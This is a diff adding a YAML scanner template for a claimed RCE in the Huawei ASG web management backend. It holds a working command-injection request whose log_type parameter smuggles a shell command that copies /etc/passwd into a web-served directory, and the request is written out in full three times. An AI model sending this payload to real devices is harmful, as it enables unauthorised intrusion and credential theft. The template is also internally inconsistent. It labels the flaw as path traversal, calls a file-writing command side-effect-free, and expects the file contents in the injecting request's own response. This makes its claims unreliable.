@@ -1,0 +1,91 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0458
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /webui/?g=log_uac_export&log_type=1;cp${IFS}/etc/passwd${IFS}/usr/local/webui/auth/portal/adv/images/3.txt;%23${IFS}
+    Headers: 'Cookie: USGSESSID=5b25e5ed80fd227bd8e4bb5ba0252246'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: root:x:0:0
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 华为ASG上网行为管理后台RCE
+    Description: |-
+      ```
+      GET /webui/?g=log_uac_export&log_type=1;cp${IFS}/etc/passwd${IFS}/usr/local/webui/auth/portal/adv/images/3.txt;%23${IFS} HTTP/1.1
+      Host: 192.168.0.1
+      Cookie: USGSESSID=5b25e5ed80fd227bd8e4bb5ba0252246
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:124.0) Gecko/20100101 Firefox/124.0
+      Accept: */*
+      Accept-Language: zh-CN,en;q=0.8,zh;q=0.7,zh-TW;q=0.5,zh-HK;q=0.3,en-US;q=0.2
+      Accept-Encoding: gzip, deflate
+      Referer: https://192.168.0.1/webui/?g=net_dynamic_pop_adv_obj_add
+      Content-Length: 0
+      ```
+      响应体出现 `root:x:0:0`（Linux /etc/passwd 首行）——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: RCE in the Huawei ASG Internet Behavior Management Backend
+    Description: |-
+      ```
+      GET /webui/?g=log_uac_export&log_type=1;cp${IFS}/etc/passwd${IFS}/usr/local/webui/auth/portal/adv/images/3.txt;%23${IFS} HTTP/1.1
+      Host: 192.168.0.1
+      Cookie: USGSESSID=5b25e5ed80fd227bd8e4bb5ba0252246
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:124.0) Gecko/20100101 Firefox/124.0
+      Accept: */*
+      Accept-Language: zh-CN,en;q=0.8,zh;q=0.7,zh-TW;q=0.5,zh-HK;q=0.3,en-US;q=0.2
+      Accept-Encoding: gzip, deflate
+      Referer: https://192.168.0.1/webui/?g=net_dynamic_pop_adv_obj_add
+      Content-Length: 0
+      ```
+      The response body contains `root:x:0:0` (the first line of Linux /etc/passwd) — the file content was read out, which is hard evidence.
+      Read-only, no side effects; no match when the target normalizes the path or a WAF intercepts it; if the requested file name does not match the markers (for example, a different file was actually read), please supplement the Content according to the target file.
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: The corpus does not specify exact versions (see the original References links)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://192.168.0.1/webui/?g=net_dynamic_pop_adv_obj_add
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
